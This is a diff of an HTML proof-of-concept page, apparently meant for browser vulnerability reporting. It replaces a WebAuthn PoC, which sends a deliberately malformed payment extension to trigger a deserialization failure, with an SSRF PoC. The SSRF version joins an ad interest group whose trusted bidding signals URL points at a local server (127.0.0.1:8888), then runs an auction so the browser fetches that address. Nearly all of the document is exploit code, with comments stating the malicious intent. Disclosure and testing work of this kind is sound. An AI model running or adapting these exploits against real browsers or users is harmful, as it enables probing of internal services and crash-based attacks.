@@ -1,77 +1,52 @@
 <!DOCTYPE html>
 <html>
 <head>
-  <title>WebAuthn Payment Extension PoC 2</title>
+<title>SSRF PoC for TrustedBiddingSignalsKVV1Requester</title>
 </head>
 <body>
-  <h1>WebAuthn Payment Extension PoC</h1>
-  <button id="registerButton">Register Credential (Step 1)</button>
-  <button id="triggerButton" disabled>Trigger Vulnerability (Step 2)</button>
-  <script>
-    let credentialId; // Store ID from registration
+<h1>SSRF PoC</h1>
+<script>
+async function runPoC() {
+  // This is the malicious URL. The browser process will be forced to request it.
+  // It points to a local server that the attacker wants to probe.
+  const maliciousUrl = 'http://127.0.0.1:8888/leaked_data';
 
-    // Step 1: Register a normal credential
-    document.getElementById('registerButton').addEventListener('click', async () => {
-      try {
-        console.log('Registering credential...');
-        const challenge = new Uint8Array(32);
-        crypto.getRandomValues(challenge);
+  const interestGroup = {
+    owner: window.location.origin,
+    name: 'ssrf-poc-group',
+    biddingLogicUrl: `${window.location.origin}/bidding_logic.js`,
+    // Set the malicious URL as the trusted bidding signals URL.
+    trustedBiddingSignalsUrl: maliciousUrl,
+    trustedBiddingSignalsKeys: ['key1', 'key2'],
+    userBiddingSignals: { signal: 1 },
+    ads: [{
+      renderURL: `${window.location.origin}/ad.html`
+    }]
+  };
 
-        const options = {
-          challenge: challenge,
-          rp: { id: location.hostname, name: 'Test RP' },
-          user: { id: new Uint8Array(16), name: 'testuser', displayName: 'Test User' },
-          pubKeyCredParams: [
-            { type: 'public-key', alg: -7 },  // ES256
-            { type: 'public-key', alg: -257 } // RS256 (fixes warning)
-          ],
-          authenticatorSelection: { userVerification: 'required' }
-        };
+  try {
+    // Join the interest group. The browser will store this configuration.
+    // The lifetime is set to 300 seconds for the PoC.
+    await navigator.joinAdInterestGroup(interestGroup, 300);
+    console.log('Successfully joined malicious interest group.');
 
-        const credential = await navigator.credentials.create({ publicKey: options });
-        credentialId = credential.id;
-        console.log('Credential registered:', credentialId);
-        document.getElementById('triggerButton').disabled = false;
-      } catch (err) {
-        console.error('Registration error:', err);
-      }
-    });
+    // Trigger an auction. This will cause the browser to fetch the
+    // trustedBiddingSignalsUrl.
+    const auctionConfig = {
+      seller: window.location.origin,
+      decisionLogicUrl: `${window.location.origin}/decision_logic.js`,
+      interestGroupBuyers: [window.location.origin]
+    };
 
-    // Step 2: Authenticate with malformed payment extension
-    document.getElementById('triggerButton').addEventListener('click', async () => {
-      if (!credentialId) {
-        console.log('Register first!');
-        return;
-      }
+    await navigator.runAdAuction(auctionConfig);
+    console.log('Auction triggered. Check your local server logs.');
 
-      try {
-        console.log('Attempting to authenticate with malformed payment...');
-        const challenge = new Uint8Array(32);
-        crypto.getRandomValues(challenge);
+  } catch (e) {
+    console.error('PoC failed:', e);
+  }
+}
 
-        const options = {
-          challenge: challenge,
-          allowCredentials: [{ type: 'public-key', id: credentialId }],
-          userVerification: 'required',
-          extensions: {
-            payment: {
-              // Malformed: Provide invalid types to cause deserialization failure
-              credentialIds: [new Uint8Array(16)],  // Expected: array of buffers, but make malformed if needed
-              payeeName: 'Test Payee',
-              payeeOrigin: location.origin,
-              total: { currency: 'USD', value: '10.00' },  // Valid total
-              instrument: 'this should be an object, not a string'  // Invalid: string instead of { displayName: string, icon: URL }
-              // Omit or malformed other fields to worsen
-            }
-          }
-        };
-
-        const credential = await navigator.credentials.get({ publicKey: options });
-        console.log('Authentication succeeded:', credential);
-      } catch (err) {
-        console.error('Authentication error:', err);
-      }
-    });
-  </script>
+runPoC();
+</script>
 </body>
 </html>
